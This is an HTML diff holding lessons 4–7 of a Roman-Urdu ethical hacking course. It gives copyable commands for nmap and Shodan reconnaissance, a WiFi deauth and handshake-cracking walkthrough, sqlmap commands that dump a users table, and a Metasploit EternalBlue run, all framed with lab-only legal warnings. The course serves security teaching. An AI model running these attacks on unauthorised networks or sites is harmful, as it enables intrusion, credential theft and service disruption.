+      <h3>⚡ Nmap — Network Mapper (Most Important Tool)</h3>
+      <p>Nmap se hum ports, services, OS aur vulnerabilities scan karte hain.</p>
+
+      <div class="cmd-block">
+        <span class="cmd">nmap 192.168.1.1</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Basic scan — top 1000 ports</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">nmap -sV 192.168.1.1</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Service version detect karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">nmap -O 192.168.1.1</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># OS detection (root chahiye)</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">nmap -sS -sV -O -A 192.168.1.1</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Full aggressive scan</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">nmap -p 1-65535 192.168.1.1</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Sab 65535 ports scan karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">nmap -sP 192.168.1.0/24</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Whole network mein live hosts dhundo (ping sweep)</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">nmap --script vuln 192.168.1.1</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Vulnerability scripts run karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">nmap -oN output.txt 192.168.1.1</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Results file mein save karo</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>📡 Netdiscover — Network Discovery</h3>
+      <div class="cmd-block">
+        <span class="cmd">sudo netdiscover -r 192.168.1.0/24</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Network mein sab devices dhundo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sudo netdiscover -i eth0</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Specific interface pe discover karo</span>
+      </div>
+      <div class="info-box tip">
+        💡 <strong>arp-scan</strong> bhi use kar sakte ho: <code>sudo arp-scan --localnet</code>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🕸 Gobuster — Directory/File Scanner</h3>
+      <p>Web servers pe hidden directories aur files dhundne ke liye:</p>
+      <div class="cmd-block">
+        <span class="cmd">gobuster dir -u http://192.168.1.100 -w /usr/share/wordlists/dirb/common.txt</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Common directories scan karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">gobuster dir -u http://target.com -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># PHP/HTML/TXT files bhi dhundo</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🔍 Shodan — Internet ka Scanner</h3>
+      <p><strong>Shodan.io</strong> pe internet-connected devices search karo (browser se bhi):</p>
+      <div class="cmd-block">
+        <span class="cmd">pip install shodan --break-system-packages</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">shodan init YOUR_API_KEY</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">shodan search "apache country:PK"</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Pakistan mein Apache servers dhundo</span>
+      </div>
+    </div>
+
+    <div class="lesson-nav-bottom">
+      <button class="btn-nav" onclick="showLesson(3)">◀ PREVIOUS</button>
+      <button class="btn-nav" onclick="showLesson(5)">NEXT: WiFi Hacking ▶</button>
+    </div>
+  </div>
+
+  <!-- ===== LESSON 5 ===== -->
+  <div class="lesson" id="lesson-5">
+    <div class="lesson-header">
+      <div class="lesson-num">05</div>
+      <div class="lesson-meta">
+        <h2>WIFI HACKING — Wireless Security Testing</h2>
+        <p>// Aircrack-ng Suite — Apne network pe practice karo sirf!</p>
+      </div>
+    </div>
+
+    <div class="info-box danger">
+      <strong>⚠ LEGAL WARNING:</strong> Ye commands SIRF apne khud ke network ya permission-liye network pe use karo. Kisi aur ka WiFi hack karna Pakistan Cyber Crime Act ke tahet illegal hai. CSK4 sirf ethical use ke liye sikhata hai.
+    </div>
+
+    <div class="card">
+      <h3>📡 Aircrack-ng Suite Overview</h3>
+      <table>
+        <tr><th>Tool</th><th>Kaam</th></tr>
+        <tr><td class="green">airmon-ng</td><td>Monitor mode on/off karo</td></tr>
+        <tr><td class="green">airodump-ng</td><td>WiFi networks scan karo, packets capture karo</td></tr>
+        <tr><td class="green">aireplay-ng</td><td>Deauthentication attack — handshake ke liye</td></tr>
+        <tr><td class="green">aircrack-ng</td><td>Captured handshake crack karo (wordlist se)</td></tr>
+        <tr><td class="green">airodump-ng</td><td>PCAP file capture karo</td></tr>
+      </table>
+    </div>
+
+    <div class="card">
+      <h3>🔧 Step 1: Monitor Mode On Karo</h3>
+      <div class="cmd-block">
+        <span class="cmd">sudo airmon-ng</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Wireless interfaces dekho</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sudo airmon-ng check kill</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Interfering processes band karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sudo airmon-ng start wlan0</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Monitor mode start — wlan0mon banega</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">iwconfig wlan0mon</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Verify karo — Mode: Monitor hona chahiye</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>📊 Step 2: Networks Scan Karo (airodump-ng)</h3>
+      <div class="cmd-block">
+        <span class="cmd">sudo airodump-ng wlan0mon</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Sab nearby networks dekho</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sudo airodump-ng --bssid AA:BB:CC:DD:EE:FF --channel 6 -w capture wlan0mon</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Specific network target karo aur capture karo</span>
+      </div>
+      <div class="info-box tip">
+        <strong>Output columns:</strong> BSSID = Router MAC | PWR = Signal | CH = Channel | ESSID = Network Name
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>💥 Step 3: Deauth Attack (Handshake ke liye)</h3>
+      <div class="cmd-block">
+        <span class="cmd">sudo aireplay-ng --deauth 10 -a AA:BB:CC:DD:EE:FF wlan0mon</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># 10 deauth packets bhejo — client reconnect karega, handshake milega</span>
+      </div>
+      <p style="margin-top:10px;color:var(--muted);font-size:0.85rem">Jab airodump window mein "WPA handshake: XX:XX:XX..." dikhne lage tab capture file ready hai.</p>
+    </div>
+
+    <div class="card">
+      <h3>🔐 Step 4: Password Crack (Wordlist Attack)</h3>
+      <div class="cmd-block">
+        <span class="cmd">sudo aircrack-ng capture-01.cap -w /usr/share/wordlists/rockyou.txt</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Handshake file ko rockyou wordlist se crack karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sudo gunzip /usr/share/wordlists/rockyou.txt.gz</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Pehle rockyou.txt extract karo agar compressed hai</span>
+      </div>
+      <div class="info-box warn">
+        <strong>⚡ Important:</strong> Weak password ho tab hi crackable hai. Strong password (12+ chars, symbols) crack nahi hogi normal wordlist se.
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🛑 Monitor Mode Band Karo</h3>
+      <div class="cmd-block">
+        <span class="cmd">sudo airmon-ng stop wlan0mon</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Monitor mode off karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sudo systemctl restart NetworkManager</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># WiFi wapas normal karo</span>
+      </div>
+    </div>
+
+    <div class="lesson-nav-bottom">
+      <button class="btn-nav" onclick="showLesson(4)">◀ PREVIOUS</button>
+      <button class="btn-nav" onclick="showLesson(6)">NEXT: Web Hacking ▶</button>
+    </div>
+  </div>
+
+  <!-- ===== LESSON 6 ===== -->
+  <div class="lesson" id="lesson-6">
+    <div class="lesson-header">
+      <div class="lesson-num">06</div>
+      <div class="lesson-meta">
+        <h2>WEB APPLICATION HACKING</h2>
+        <p>// Burp Suite, SQLmap, Nikto — OWASP Top 10</p>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🌐 OWASP Top 10 — Sabse Common Vulnerabilities</h3>
+      <table>
+        <tr><th>#</th><th>Vulnerability</th><th>Simple Urdu mein</th></tr>
+        <tr><td class="green">01</td><td>Broken Access Control</td><td>User woh pages dekh le jo nahi dekhne chahiye</td></tr>
+        <tr><td class="green">02</td><td>Cryptographic Failures</td><td>Passwords plain text mein stored</td></tr>
+        <tr><td class="green">03</td><td>Injection (SQL, CMD)</td><td>Database ya system mein malicious code daalna</td></tr>
+        <tr><td class="green">04</td><td>Insecure Design</td><td>Architecture hi galat hai</td></tr>
+        <tr><td class="green">05</td><td>Security Misconfiguration</td><td>Default passwords, unnecessary features on</td></tr>
+        <tr><td class="green">06</td><td>XSS (Cross-Site Scripting)</td><td>Browser mein script inject karna</td></tr>
+        <tr><td class="green">07</td><td>Auth Failures</td><td>Login bypass, weak passwords</td></tr>
+        <tr><td class="green">08</td><td>SSRF</td><td>Server ko internal requests karwana</td></tr>
+      </table>
+    </div>
+
+    <div class="card">
+      <h3>🔫 SQLmap — SQL Injection Automation</h3>
+      <div class="info-box danger">
+        ⚠ <strong>DVWA, WebGoat, HackTheBox jaise lab environments mein hi use karo!</strong>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit#" --cookie="security=low; PHPSESSID=abc123"</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># SQL injection test karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sqlmap -u "http://target/page.php?id=1" --dbs</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Databases list karo</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sqlmap -u "http://target/page.php?id=1" -D dbname --tables</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Database ki tables dekho</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sqlmap -u "http://target/page.php?id=1" -D dbname -T users --dump</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Users table dump karo</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🕷 Nikto — Web Server Scanner</h3>
+      <div class="cmd-block">
+        <span class="cmd">nikto -h http://192.168.1.100</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Web server vulnerabilities scan</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">nikto -h http://192.168.1.100 -o report.html -Format html</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># HTML report generate karo</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🧰 Burp Suite — Web Proxy (Professional Tool)</h3>
+      <div class="cmd-block">
+        <span class="cmd">burpsuite &</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Burp Suite launch karo background mein</span>
+      </div>
+      <p style="color:var(--text);font-size:0.9rem;margin:10px 0">Burp Suite use karne ka tarika:</p>
+      <ol style="padding-left:20px;color:var(--text);font-size:0.9rem;line-height:1.8">
+        <li>Proxy → Intercept ON karo</li>
+        <li>Browser mein Burp proxy set karo: <strong style="color:var(--cyan)">127.0.0.1:8080</strong></li>
+        <li>Website pe request karo — Burp mein intercept hogi</li>
+        <li>Repeater mein send karo aur modify karke test karo</li>
+        <li>Intruder se automated attacks karo</li>
+      </ol>
+      <div class="info-box tip">
+        💡 <strong>Practice ke liye:</strong> DVWA install karo — <code>sudo apt install dvwa</code>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🔑 Metasploit Framework — Exploitation</h3>
+      <div class="cmd-block">
+        <span class="cmd">sudo msfconsole</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Metasploit launch karo</span>
+      </div>
+      <div class="cmd-block no-prefix">
+        <span class="cmd">msf6 &gt; search eternalblue<br>msf6 &gt; use exploit/windows/smb/ms17_010_eternalblue<br>msf6 &gt; set RHOSTS 192.168.1.100<br>msf6 &gt; run</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Lab mein EternalBlue test karo</span>
+      </div>
+      <div class="info-box warn">
+        ⚡ <strong>Metasploit sirf authorized systems pe use karo</strong> — Metasploitable VM ya HackTheBox jaise labs pe practice karo.
+      </div>
+    </div>
+
+    <div class="lesson-nav-bottom">
+      <button class="btn-nav" onclick="showLesson(5)">◀ PREVIOUS</button>
+      <button class="btn-nav" onclick="showLesson(7)">NEXT: Reporting ▶</button>
+    </div>
+  </div>
+
+  <!-- ===== LESSON 7 ===== -->
+  <div class="lesson" id="lesson-7">
+    <div class="lesson-header">
+      <div class="lesson-num">07</div>
+      <div class="lesson-meta">
+        <h2>REPORTING & CAREER PATH</h2>
+        <p>// Professional pentest report, certifications, aage kya karna hai</p>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>📋 Pentest Report — Professional Report Kaise Likhen</h3>
+      <p>Har pentest ke baad ek professional report likhna zaroori hai. Client ko batao kya mila aur kaise fix karein.</p>
+      <table>
+        <tr><th>Section</th><th>Content</th></tr>
+        <tr><td class="green">Executive Summary</td><td>Non-technical overview — management ke liye</td></tr>
+        <tr><td class="green">Scope</td><td>Kya test kiya, kya nahi kiya</td></tr>
+        <tr><td class="green">Methodology</td><td>Kaise test kiya (OWASP, PTES)</td></tr>
+        <tr><td class="green">Findings</td><td>Har vulnerability — Risk level ke saath</td></tr>
+        <tr><td class="green">Evidence</td><td>Screenshots, logs, proof</td></tr>
+        <tr><td class="green">Recommendations</td><td>Har issue ka fix kaise karein</td></tr>
+        <tr><td class="green">Conclusion</td><td>Overall security posture</td></tr>
+      </table>
+    </div>
+
+    <div class="card">
+      <h3>⚠ CVSS — Vulnerability Risk Rating</h3>
+      <div class="grid-2">
+        <div>
+          <div class="info-box success"><strong>LOW (0.1-3.9):</strong> Minor issues — jaldi fix karo</div>
+          <div class="info-box tip"><strong>MEDIUM (4.0-6.9):</strong> Significant — plan karke fix karo</div>
+        </div>
+        <div>
+          <div class="info-box warn"><strong>HIGH (7.0-8.9):</strong> Serious — urgent fix</div>
+          <div class="info-box danger"><strong>CRITICAL (9.0-10.0):</strong> Emergency — ABHI fix karo!</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🛠 Useful Reporting Tools</h3>
+      <div class="cmd-block">
+        <span class="cmd">sudo apt install cherrytree -y</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Notes organize karne ka tool</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sudo apt install recordmydesktop -y</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Screen record karo (evidence ke liye)</span>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">screenshot-tool  # Ya CTRL+SHIFT+PrintScreen</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+        <span class="comment"># Screenshots lo findings ke</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🎯 Practice Platforms (FREE)</h3>
+      <table>
+        <tr><th>Platform</th><th>Level</th><th>Best For</th></tr>
+        <tr><td class="cyan">TryHackMe.com</td><td><span class="badge green">BEGINNER</span></td><td>Guided learning, step by step</td></tr>
+        <tr><td class="cyan">HackTheBox.com</td><td><span class="badge orange">INTERMEDIATE</span></td><td>Real-world CTF challenges</td></tr>
+        <tr><td class="cyan">VulnHub.com</td><td><span class="badge orange">INTERMEDIATE</span></td><td>Download VMs, local practice</td></tr>
+        <tr><td class="cyan">DVWA (local)</td><td><span class="badge green">BEGINNER</span></td><td>Web app pentesting basics</td></tr>
+        <tr><td class="cyan">PortSwigger Web Academy</td><td><span class="badge green">BEGINNER</span></td><td>Burp Suite + Web hacking</td></tr>
+      </table>
+    </div>
+
+    <div class="card">
+      <h3>🏆 Certifications — Career Ke Liye</h3>
+      <table>
+        <tr><th>Cert</th><th>Level</th><th>Kya Sikhata Hai</th></tr>
+        <tr><td class="green">CompTIA Security+</td><td><span class="badge green">ENTRY</span></td><td>Security fundamentals</td></tr>
+        <tr><td class="green">CEH (EC-Council)</td><td><span class="badge orange">INTERMEDIATE</span></td><td>Ethical Hacking concepts</td></tr>
+        <tr><td class="green">OSCP (Offensive Security)</td><td><span class="badge red">ADVANCED</span></td><td>Practical pentest — hands-on 24hr exam!</td></tr>
+        <tr><td class="green">eJPT (eLearnSecurity)</td><td><span class="badge green">BEGINNER</span></td><td>Junior pentest — affordable</td></tr>
+        <tr><td class="green">PNPT (TCM Security)</td><td><span class="badge orange">INTERMEDIATE</span></td><td>Practical Network Pentest</td></tr>
+      </table>
+      <div class="info-box tip">
+        💡 <strong>CSK4 Recommendation:</strong> Pehle TryHackMe → eJPT → PNPT → OSCP — ye path best hai aur affordable bhi hai!
+      </div>
+    </div>
+
+    <div class="card">
+      <h3>🚀 Quick Reference — Sabse Important Commands</h3>
+      <div class="cmd-block">
+        <span class="cmd">sudo apt update && sudo apt upgrade -y  # System update</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">nmap -sV -O target_ip  # Service + OS scan</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sudo airmon-ng start wlan0  # Monitor mode</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">msfconsole  # Metasploit</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">sqlmap -u "URL?id=1" --dbs  # SQL injection</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+      <div class="cmd-block">
+        <span class="cmd">gobuster dir -u http://target -w /usr/share/wordlists/dirb/common.txt  # Dir scan</span>
+        <button class="cmd-copy" onclick="copyCmd(this)">COPY</button>
+      </div>
+    </div>
+
+    <div class="info-box success" style="margin-top:20px;font-size:1rem">
+      🎉 <strong>Congratulations! Aapne 7/7 Lessons complete kar liye!</strong><br>
+      Ab TryHackMe pe practice shuru karo. Remember: Ethical hacking = permission + skill + report. CSK4 always supports ethical use!
+    </div>
+
+    <div class="lesson-nav-bottom">
+      <button class="btn-nav" onclick="showLesson(6)">◀ PREVIOUS</button>
+      <button class="btn-nav" onclick="showLesson(1)" style="color:var(--accent);border-color:var(--accent)">🔄 RESTART COURSE</button>
+    </div>
+  </div>
+
+</div><!-- end main -->
+
+<footer>
+  Made with <span>♥</span> by <span>CSK4</span> — Basim Bin Malik Khan &nbsp;|&nbsp;
+  Ethical Hacking &amp; Penetration Testing Course &nbsp;|&nbsp;
+  <span>WAPDA Office, Vehari</span> &nbsp;|&nbsp;
+  <span class="blink">▮</span> Always hack ethically.
+</footer>
+
+<script>
+  let currentLesson = 1;
+
+  function showLesson(n) {
+    // Hide all
+    document.querySelectorAll('.lesson').forEach(l => l.classList.remove('active'));
+    document.querySelectorAll('.nav-btn').forEach(b => b.classList.remove('active'));
+
+    // Show selected
+    document.getElementById('lesson-' + n).classList.add('active');
+    document.querySelectorAll('.nav-btn')[n-1].classList.add('active');
+
+    // Update progress
+    const dots = document.querySelectorAll('.prog-dot');
+    dots.forEach((d, i) => {
+      d.classList.toggle('done', i < n);
+    });
+    document.getElementById('prog-label').textContent = n + '/7';
+    currentLesson = n;
+
+    // Scroll to top
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+  }
+
+  function copyCmd(btn) {
+    const block = btn.closest('.cmd-block');
+    const cmdEl = block.querySelector('.cmd');
+    const text = cmdEl.textContent.trim();
+    navigator.clipboard.writeText(text).then(() => {
+      const orig = btn.textContent;
+      btn.textContent = 'COPIED!';
+      btn.style.color = 'var(--green)';
+      setTimeout(() => { btn.textContent = orig; btn.style.color = ''; }, 1500);
+    }).catch(() => {
+      btn.textContent = 'ERROR';
+      setTimeout(() => { btn.textContent = 'COPY'; }, 1500);
+    });
+  }
+
+  // Keyboard navigation
+  document.addEventListener('keydown', e => {
+    if (e.key === 'ArrowRight' && currentLesson < 7) showLesson(currentLesson + 1);
+    if (e.key === 'ArrowLeft' && currentLesson > 1) showLesson(currentLesson - 1);
+  });
+
+  // Terminal typing effect on load
+  const logo = document.querySelector('.logo');
+  logo.style.opacity = '0';
+  setTimeout(() => { logo.style.transition = 'opacity 0.5s'; logo.style.opacity = '1'; }, 200);
+</script>
+</body>
+</html>
